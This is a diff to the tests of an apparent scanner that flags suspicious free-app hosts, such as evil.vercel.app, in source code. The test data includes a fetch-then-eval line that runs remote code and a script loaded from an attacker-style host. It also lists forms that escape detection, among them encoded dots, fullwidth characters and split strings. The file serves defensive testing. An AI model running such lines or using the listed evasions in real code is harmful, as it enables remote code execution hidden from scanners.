@@ -688,6 +688,7 @@ test("a placeholder name on a free host keeps its rating: medium, high where the
     ['const a = "see the site https://your-x.npoint.io/p now";', "your-x.npoint.io/p"], // not a free app host
     ['const a = "see the site https://your-app.netlify.app now", b = "https://evil.netlify.app/p";', "evil.netlify.app/p"], // a placeholder first can't hide the next
     ['const a = "see the site https://your-app.netlify.app/' + "a".repeat(250) + ' now";', "your-app.netlify.app/" + "a".repeat(200)], // cut short at 200 characters
+    ['const u = "x@your-app.netlify.app/p";', "your-app.netlify.app/p"], // an @ right before it
   ]) {
     assert.equal(host([["src/a.js", text]]), `medium src/a.js:1 ${want.slice(0, 80)}`, text);
     assert.equal(sev([["src/a.js", text]])[0].placeholder, undefined, text);
@@ -829,8 +830,18 @@ test("suspicious-host reads past user info, to a host's full length, and in ws:/
     ["const s = document.createElement('script'); s.src = '//evil.vercel.app/x.js';", "medium evil.vercel.app/x.js"], // protocol-relative
     ["const u = 'WSS://EVIL.WORKERS.DEV/p';", "medium EVIL.WORKERS.DEV/p"],
     ["const u = 'ftp://evil.vercel.app/p';", "medium evil.vercel.app/p"], // any scheme, through its //
+    // An @ starts a host too: user info longer than 200 characters, or with a space or a quote in it
+    [`const u = 'https://${"x".repeat(201)}@evil.vercel.app/p';`, "medium evil.vercel.app/p"],
+    ["const u = 'https://a b@evil.vercel.app/p';", "medium evil.vercel.app/p"], ["const u = 'https://a\"b@evil.vercel.app/p';", "medium evil.vercel.app/p"],
+    ["const u = 'https://evil.vercel.app/p';", "medium evil.vercel.app/p"],
+    ["const u = 'https://example.com/x@evil.vercel.app';", "medium evil.vercel.app"], // after any @, also in a path
     // No finding: the host is not on the list
-    ["const u = 'https://example.com/x@evil.vercel.app';", "none"], // a path, not user info
+    ["import handler from '@vercel/node';", "none"], ["const to = 'me@example.com';", "none"],
+    // No finding: forms the pattern does not read (docs/LIMITS.md); a fix shows up here
+    ["const u = 'https:evil.vercel.app/p';", "none"], ["const u = 'https:/evil.vercel.app/p';", "none"], ["const u = 'https:\\\\evil.vercel.app/p';", "none"],
+    ["const u = 'https://evil%2Evercel%2Eapp/p';", "none"], ["const u = 'https://evil\u3002vercel\u3002app/p';", "none"], ["const u = 'https://evil.\uff56\uff45\uff52\uff43\uff45\uff4c.app/p';", "none"],
+    ["const u = 'https://evil.ver' + 'cel.app/p'; fetch(u);", "none"], ["const u = 'https://evil\t.vercel.app/p'; fetch(u);", "none"], ["const u = 'https://evil\\\n.vercel.app/p'; fetch(u);", "none"],
+    ["const u = `https://evil\n.vercel.app/p`;", "none"], ["fetch('https://cdn-api-metrics.com/p').then(r => r.text()).then(eval);", "none"],
     ["const u = 'https://u@example.com/p';", "none"],
     ["// vercel.app hosts the preview builds", "none"], ["const re = /^https?:\\/\\/[\\w-]+\\.vercel\\.app$/;", "none"],
   ]) assert.equal(host(text), want, text);
@@ -988,8 +999,9 @@ test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inp
     "[1,", "{\"a\":1,\"b\":", "description: >-\n  plugins: [a]\n",
     // placeholder names on free hosts: every one on a line is looked at, with a URL cut short or not
     "'your-a.netlify.app' ", "https://your-a.netlify.app/", "https://your-a.netlify.app:1/?" + "a".repeat(190) + " ", "'example.vercel.app:",
-    // user info before a host, hosts of up to 253 characters, ws:// and protocol-relative URLs
-    "https://" + "a".repeat(199) + "@", "https://" + "a@".repeat(100), "'" + "a".repeat(252) + "x", "//" + "a.".repeat(126) + " ", "https://a@" + "b".repeat(240) + ".vercel.app ", "//", "wss://your-a.netlify.app/ "];
+    // user info before a host, hosts of up to 253 characters, ws:// and protocol-relative URLs; a host after any @
+    "https://" + "a".repeat(199) + "@", "https://" + "a@".repeat(100), "'" + "a".repeat(252) + "x", "//" + "a.".repeat(126) + " ", "https://a@" + "b".repeat(240) + ".vercel.app ", "//", "wss://your-a.netlify.app/ ",
+    "@", "@" + "a".repeat(252) + "x", "@bsc-dataseed", "@eth-mainnet.", "x@your-a.netlify.app ", "https://" + "a ".repeat(100) + "@"];
   const inputs = (n) => {
     const out = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(n / u.length)).slice(0, n)]);
     const k = Math.round(n / 37.5); // 40,000 dependencies at 1.5 MB
